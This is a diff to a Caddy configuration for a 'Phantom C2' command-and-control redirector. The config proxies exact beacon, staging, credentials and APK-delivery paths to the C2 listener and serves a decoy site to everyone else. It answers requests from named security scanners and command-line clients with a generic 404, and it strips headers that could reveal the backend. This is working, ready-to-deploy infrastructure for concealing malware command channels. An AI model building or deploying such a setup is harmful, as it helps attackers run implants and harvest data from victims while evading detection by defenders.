@@ -1,25 +1,77 @@
-# Phantom C2 — Caddy Redirector (Docker deployment)
-# Traffic shape: /api/v1/*, /api/v2/*, /cdn-cgi/*, /common/oauth2/*, /v1.0/*, /connect/*, /app/* -> Phantom C2 upstream
-# Everything else -> static decoy site from ./site (served for the www domain only)
+# Phantom C2 — Caddy Redirector (hardened)
+#
+# Edge contract:
+#   - Only the exact C2 profile routes are proxied to the Phantom listener.
+#     Default profile (configs/profiles/default.yaml):
+#       POST /api/v1/auth     (registration)
+#       POST /api/v1/status   (check-in)
+#     Aux routes: staging (/api/v1/update), mobile endpoints, APK delivery,
+#     and the profile's decoy endpoints.
+#     If you switch profiles, update the paths below to match.
+#   - Beacon endpoints accept POST only.
+#   - Scanner / headless User-Agents and requests with no User-Agent are
+#     rejected at the edge with a plain 404.
+#   - Request bodies are capped (listener accepts up to 10MB).
+#   - Everything else falls through to the static decoy site.
+#
+# C2_UPSTREAM defaults to the Docker host gateway (docker0) on :8080.
+
+(c2_proxy) {
+    reverse_proxy {$C2_UPSTREAM:172.17.0.1:8080} {
+        header_up X-Real-IP {remote_host}
+        header_up -X-Forwarded-For
+        header_up -Via
+        header_down -Via
+        transport http {
+            read_timeout 120s
+            write_timeout 120s
+        }
+    }
+}
 
 www.{$C2_DOMAIN} {
-    # OPSEC: JSON logs for review; switch to `output discard` in production
     log {
         output stdout
         format json
     }
 
-    # C2 profile paths -> forward to the Phantom listener
-    # C2_UPSTREAM is optional in .env (defaults to the Docker host gateway)
-    @c2 path /api/v1/* /api/v2/* /cdn-cgi/* /common/oauth2/* /v1.0/* /connect/* /app/*
+    tls {
+        protocols tls1.2 tls1.3
+    }
 
-    handle @c2 {
-        reverse_proxy {$C2_UPSTREAM:172.17.0.1:8080} {
-            header_up X-Real-IP {remote_host}
-            transport http {
-                read_timeout 120s
-            }
-        }
+    # Cap request bodies (beacon listener allows up to 10MB for file results).
+    request_body {
+        max_size 12MB
+    }
+
+    # Scanner / headless-client User-Agents -> generic 404.
+    @scanner header_regexp User-Agent (?i)(sqlmap|nikto|nmap|masscan|zgrab|zmap|dirbuster|gobuster|ffuf|feroxbuster|whatweb|nuclei|wpscan|dirb|wfuzz|subfinder|amass|curl/|wget/|python-requests|python-urllib|go-http-client|libwww-perl|scrapy|postmanruntime|insomnia|powershell|mozilla/4\.0|headlesschrome|phantomjs)
+    @no_ua {
+        not header User-Agent *
+    }
+
+    handle @scanner {
+        respond "Not Found" 404
+    }
+    handle @no_ua {
+        respond "Not Found" 404
+    }
+
+    # Beacon endpoints — POST only, exact paths from the active profile.
+    @c2_beacon {
+        path /api/v1/auth /api/v1/status
+        method POST
+    }
+    handle @c2_beacon {
+        import c2_proxy
+    }
+
+    # Auxiliary C2 routes (staging, mobile, APK delivery, profile decoys).
+    @c2_aux {
+        path /api/v1/update /api/v1/mobile/* /api/v1/creds /app /app/download /app/qr /api/v1/health /api/v1/version
+    }
+    handle @c2_aux {
+        import c2_proxy
     }
 
     # Decoy: static site for everyone else
@@ -28,20 +80,26 @@ www.{$C2_DOMAIN} {
         file_server
     }
 
-    # Strip backend/server headers + set a plausible security posture
+    # Strip backend/server headers + plausible security posture
     header {
         -Server
+        -Via
         -X-Powered-By
+        -X-AspNet-Version
+        -X-AspNetMvc-Version
+        Strict-Transport-Security "max-age=31536000; includeSubDomains"
         X-Frame-Options "SAMEORIGIN"
         X-Content-Type-Options "nosniff"
         Referrer-Policy "no-referrer"
+        Permissions-Policy "geolocation=(), microphone=(), camera=()"
     }
 
-    # Strip Server + keep the same security headers on error responses too
+    # Same posture on error responses
     handle_errors {
         root * /srv
         header {
             -Server
+            -Via
             -X-Powered-By
             X-Frame-Options "SAMEORIGIN"
             X-Content-Type-Options "nosniff"
